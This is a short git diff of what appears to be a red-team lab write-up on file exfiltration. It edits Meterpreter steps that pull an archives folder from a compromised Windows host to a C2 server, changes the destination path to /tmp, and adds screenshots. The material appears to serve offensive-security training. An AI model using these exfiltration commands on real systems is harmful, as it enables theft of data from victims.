@@ -47,10 +47,14 @@
 # 🌲Part B: File Exfiltration🌲
 **Read the Meterpreter documentation on exfiltration commands**
 ### ⚡1. Use the download command to transfer each archive from C:\temp\ to your c2 server⚡
-   * `download -r C:\\temp\\archives /home/kali/Desktop/`
+   * `download -r C:\\temp\\archives /tmp`
+<img width="493" height="173" alt="image" src="https://github.com/user-attachments/assets/f21bb6c5-48ca-4a7d-9410-c1f8de9c30ff" />
+
 
 ### ⚡2. Verify each file transferred completely to your c2⚡
-   * `ls -la ~/Desktop/`
+   * `ls -la /tmp`
+<img width="506" height="341" alt="image" src="https://github.com/user-attachments/assets/d0b5fee2-bd09-47d6-84a2-57524b0047aa" />
+
 
 
 
